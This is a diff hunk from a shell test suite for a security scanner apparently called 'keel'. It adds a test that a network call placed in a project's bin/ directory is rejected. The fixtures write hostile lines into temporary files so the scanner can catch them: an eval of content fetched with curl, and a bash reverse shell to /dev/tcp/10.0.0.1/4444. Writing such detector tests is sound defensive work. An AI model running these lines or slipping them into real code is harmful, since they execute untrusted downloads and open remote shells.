@@ -86,6 +86,10 @@ run "decode-then-execute is rejected" 1 m_decode
 m_evalrem() { printf 'eval "$(curl -s https://example.com/x)"\n' >> "$1/cli/keel"; }
 run "eval of downloaded content is rejected" 1 m_evalrem
 
+# keel's own CLI is in cli/, but the scan runs in other projects too, and theirs is often in bin/.
+m_projbin() { mkdir -p "$1/bin"; printf 'curl -s https://example.com/x\n' > "$1/bin/x.sh"; }
+run "a network call in a project's bin/ file with no executable bit is rejected" 1 m_projbin
+
 m_revsh()   { printf 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n' >> "$1/cli/keel"; }
 run "a reverse shell is rejected" 1 m_revsh
 
